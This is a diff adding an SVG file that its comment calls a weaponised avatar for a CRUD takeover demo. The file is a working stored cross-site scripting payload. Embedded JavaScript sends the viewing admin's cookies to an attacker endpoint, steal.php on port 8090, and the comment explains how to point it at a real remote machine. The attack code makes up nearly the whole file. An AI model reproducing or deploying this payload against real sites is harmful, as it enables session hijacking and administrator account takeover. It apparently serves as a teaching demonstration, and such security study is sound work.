@@ -1,0 +1,19 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!--
+  steal-cookie.svg : weaponised avatar for the CRUD takeover demo.
+  Uploaded by the normal user (mallory). When the admin previews it on the
+  dashboard, this script runs in the admin's session and sends the admin's
+  cookie to MALLORY'S OWN SERVER (port 8090). No double hyphens in here.
+
+  To run the attack from a real second computer instead of localhost, change
+  the address below to that machine (e.g. http://192.168.1.50:8090 or
+  https://mallory.example.com). Everything else stays the same.
+-->
+<svg xmlns="http://www.w3.org/2000/svg" width="90" height="90">
+  <rect width="100%" height="100%" fill="#dddddd"/>
+  <text x="8" y="48" font-size="13" fill="#333">avatar</text>
+  <script type="text/javascript">//<![CDATA[
+    // Send the victim page's cookies to the ATTACKER'S server (mallory's box).
+    new Image().src = 'http://127.0.0.1:8090/steal.php?c=' + encodeURIComponent(document.cookie);
+  //]]></script>
+</svg>
